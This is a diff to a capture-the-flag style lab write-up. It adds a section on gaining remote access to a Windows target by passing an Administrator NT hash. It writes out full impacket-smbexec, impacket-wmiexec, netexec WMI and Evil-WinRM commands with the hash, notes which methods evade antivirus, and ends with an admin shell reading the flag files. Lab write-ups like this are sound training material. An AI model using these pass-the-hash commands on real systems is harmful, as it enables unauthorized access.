@@ -482,7 +482,7 @@ aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac
 
 ## Obtain remote access
 
-- The final step in the exploiting is actually using the Administrator NT hash, and landing a
+- The final step in the exploitation is actually using the Administrator's NT hash, and landing a
 shell on  the target.
 - To achieve this, a number of methods were attempted.
 
@@ -518,5 +518,69 @@ SMB         10.124.249.4    445    CARBON           [+] Executed command via wmi
 
 ![netexec smb for remote access](./21.png)
 
+
+### `impacket-smbexec`
+
+- `impacket-smbexec` is another way to obtain command execution on a Windows server using an NT Hash.
+- It creates a temporary Windows service (formally named `BTOBTO`), which runs a command string with `cmd.exe`.
+- It routes the output of the command to a temporary file hosted on an administrative share like `C$\_output` and reads the file to display it, then deletes it.
+
+```
+impacket-smbexec -hashes "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" 'standoff.stf/Administrator@10.124.249.4'
+```
+
+![Impacket-smbexec errors out](./22.png)
+
+- We obtain the error above `STATUS_OBJECT_NAME_NOT_FOUND`, which suggests that an AV might have terminated the service or deleted the hidden output file before `smbexec` could read it. Since the file disappeared, impacket throws an error about the object name not found.
+
+
+### `impacket-wmiexec`
+
+- This module of impacket uses the Windows Management Instrumention (WMI), which is a Microsoft's built-in framework for querying system info, automating tasks, and managing Windows devices locally or remotely. 
+- Unlike `psexec` and `smbexec`, which create files or services on the target system, `wmiexec` uses WMI to spawn a semi-interactive shell under the `WmiPrvSE.exe` process provider. It doesn't create services or temporary executables, thus making it harder for AV to flag.
+- However, executing `impacket-wmiexec` got stuck.
+
+```
+impacket-wmiexec -hashes "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" standoff.stf/Administrator@10.124.249.4
+```
+
+![impacket-wmiexec stuck](./23.png)
+
+
+### `nxc wmi`
+
+- The next command which was also tested was `netexec wmi` sub command, which also uses WMI to achieve remote
+command execution.
+- Executing it resulted into the error `RPC_S_ACCESS_DENIED`
+
+```
+nxc wmi 10.124.249.4 -d standoff.stf -u Administrator -H "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" -x 'whoami'
+```
+
+![nxc wmi](./24.png)
+
+
+### `Evil-WinRM`
+
+- `Evil-WinRM` is an opensource ruby-based shell to establish interactive PowerShell sessions on remote Windows systems over the Windows Remote Management (WinRM) protocol.
+- WinRM typically operates on ports 5985 (http) or 5986 (https), and behaves almost like standard web traffic, so firewalls almost always leave it.
+- Port 5985 was found to be opened during Reconnaissance, so authenticating against it using the Administrator's hash was also tested.
+
+```
+evil-winrm -i 10.124.249.4 -u Administrator -H 2025795511c87497c788b762fe6321ac
+```
+
+![evil-winrm Admin shell](./25.png)
+
+- An Administrator shell was obtained on the target, and the last 2 flags were obtained.
+
+
+```
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> type lpe.flag
+9f4f43a4-54d5-4132-acc9-eb64c58fe537
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> type ue.flag
+bf24b87c-b80e-4951-828e-ad72880aae6e
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> 
+```
 
 ## Ref
